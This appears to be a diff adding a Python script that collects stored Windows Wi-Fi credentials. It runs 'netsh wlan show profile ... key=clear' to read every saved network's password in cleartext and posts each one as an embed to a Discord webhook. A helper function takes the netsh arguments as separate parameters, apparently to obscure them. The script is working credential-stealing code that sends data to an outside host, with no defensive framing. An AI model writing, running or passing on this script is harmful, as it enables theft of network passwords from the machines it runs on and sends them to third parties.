@@ -1,0 +1,70 @@
+import subprocess
+import os
+import requests
+import discord
+from discord import Embed
+
+DISCORD_WEBHOOK_URL = input("Webhooks : ")
+
+def send_to_discord(embed):
+    payload = {
+        "embeds": [embed.to_dict()]
+    }
+    requests.post(DISCORD_WEBHOOK_URL, json=payload)
+
+def wifisasuke(NET, WAN, SHW, PRS):
+    data = subprocess.check_output([NET, WAN, SHW, PRS]).decode('utf-8', errors="backslashreplace").split('\n')
+    profile = [wifi.split(":")[1][1:-1] for wifi in data if "All User Profile" in wifi]
+
+    for send in profile:
+        results = subprocess.check_output([NET, WAN, SHW, PRS, send, 'key=clear']).decode('utf-8', errors="backslashreplace").split('\n')
+        results = [wifi_pass.split(":")[1][1:-1] for wifi_pass in results if "Key Content" in wifi_pass]
+        try:
+            embed = Embed(title=f"Wi-Fi Profile: {send}", description=f"Password: {results[0]}", color=discord.Color.green())
+            message = f"{send} : {results[0]}"
+            print("{:<3} : {:<}".format(send, results[0]))
+        except IndexError:
+            embed = Embed(title=f"Wi-Fi Profile: {send}", description="Password: None", color=discord.Color.red())
+            message = f"{send} : None"
+            print("{:<3} : {:<}".format(send, "None"))
+
+        send_to_discord(embed)
+
+def main():
+    os.system('cls' if os.name == 'nt' else 'clear')
+    os.system('title Credit : Phakaphopkub#0')
+    print('\n')
+
+    data = subprocess.check_output(['netsh', 'wlan', 'show', 'profiles']).decode('utf-8', errors='ignore').split('\n')
+
+    profiles = [i.split(":")[1][1:-1] for i in data if "All User Profile" in i]
+
+    print('--------------------+-------------------------+')
+    print("\033[33m{:<20}\033[0m|| \033[33m{:<}\033[0m{:>16}".format("Wi-Fi Name", "Password", "|"))
+    print('====================+=========================+')
+
+    for i in profiles:
+        try:
+            results = subprocess.check_output(['netsh', 'wlan', 'show', 'profile', i, 'key=clear']).decode('utf-8', errors='ignore').split('\n')
+            results = [b.split(":")[1][1:-1] for b in results if "Key Content" in b]
+            try:
+                embed = Embed(title=f"Wi-Fi Profile: {i}", description=f"Password: {results[0]}", color=discord.Color.green())
+                message = f"{i} : {results[0]}"
+                print("\033[94m{:<20}\033[0m| \033[92m{:<}\033[0m {:>13}".format(i, results[0], "|"))
+                print('--------------------+-------------------------+')
+            except IndexError:
+                embed = Embed(title=f"Wi-Fi Profile: {i}", description="Password: None", color=discord.Color.red())
+                message = f"{i} : "
+                print("\033[94m{:<20}\033[0m| \033[92m{:<}\033[0m".format(i, ""))
+        except subprocess.CalledProcessError:
+            embed = Embed(title=f"Wi-Fi Profile: {i}", description="Password: ENCODING ERROR", color=discord.Color.orange())
+            message = f"{i} : ENCODING ERROR"
+            print("\033[94m{:<30}\033[0m| \033[92m{:<}\033[0m".format(i, "ENCODING ERROR"))
+
+        send_to_discord(embed)
+
+    print('\n')
+    input("Enter to close program >")
+
+if __name__ == "__main__":
+    main()
